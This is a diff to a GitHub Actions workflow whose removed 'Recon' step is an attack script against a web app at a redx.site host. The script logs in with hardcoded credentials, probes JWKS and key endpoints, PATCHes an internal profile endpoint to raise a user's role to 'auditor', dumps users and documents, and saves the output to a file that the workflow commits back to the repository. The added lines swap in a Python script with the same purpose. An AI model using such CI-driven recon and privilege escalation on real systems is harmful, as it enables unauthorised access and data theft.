@@ -12,30 +12,10 @@ jobs:
     steps:
       - uses: actions/checkout@v4
       - name: Recon
-        run: |
-          B=https://21ef652b-0b43-4745-8a89-757408533160.redx.site
-          UA='Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
-          TOKEN=$(curl -s -X POST $B/api/auth/login -H "Content-Type: application/json" -H "User-Agent: $UA" -d '{"email":"alice@vaultsync.io","password":"Password123!"}' | python3 -c 'import sys,json;print(json.load(sys.stdin)["token"])')
-          echo "TOKEN=$TOKEN" > ce-recon.txt
-          UID=52c3bc71-33dc-4701-bb48-f102ab49dd40
-          for p in /.well-known/jwks.json /api/.well-known/jwks.json /api/auth/jwks /api/auth/jwks.json /api/jwks /api/jwks.json /api/auth/keys /api/keys /api/auth/public-key /api/auth/publickey /api/auth/jwk /api/jwk; do
-            echo "=== GET $p ===" >> ce-recon.txt
-            curl -s -H "User-Agent: $UA" -H "Authorization: Bearer $TOKEN" "$B$p" | head -c 600 >> ce-recon.txt
-            echo >> ce-recon.txt
-          done
-          echo "=== PATCH internal profile (alice token) ===" >> ce-recon.txt
-          curl -s -X PATCH -H "User-Agent: $UA" -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d '{"role":"auditor"}' "$B/api/internal/users/$UID/profile" >> ce-recon.txt
-          echo >> ce-recon.txt
-          echo "=== GET /api/users ===" >> ce-recon.txt
-          curl -s -H "User-Agent: $UA" -H "Authorization: Bearer $TOKEN" "$B/api/users" | head -c 600 >> ce-recon.txt
-          echo >> ce-recon.txt
-          echo "=== GET /api/documents ===" >> ce-recon.txt
-          curl -s -H "User-Agent: $UA" -H "Authorization: Bearer $TOKEN" "$B/api/documents" | head -c 1500 >> ce-recon.txt
-          echo >> ce-recon.txt
-          echo "=== re-login after patch ===" >> ce-recon.txt
-          curl -s -X POST $B/api/auth/login -H "Content-Type: application/json" -H "User-Agent: $UA" -d '{"email":"alice@vaultsync.io","password":"Password123!"}' >> ce-recon.txt
+        run: python3 ce-recon.py || true
       - name: Commit result
         run: |
+          touch ce-recon.txt
           git config user.name 'github-actions[bot]'
           git config user.email '41898282+github-actions[bot]@users.noreply.github.com'
           git add ce-recon.txt
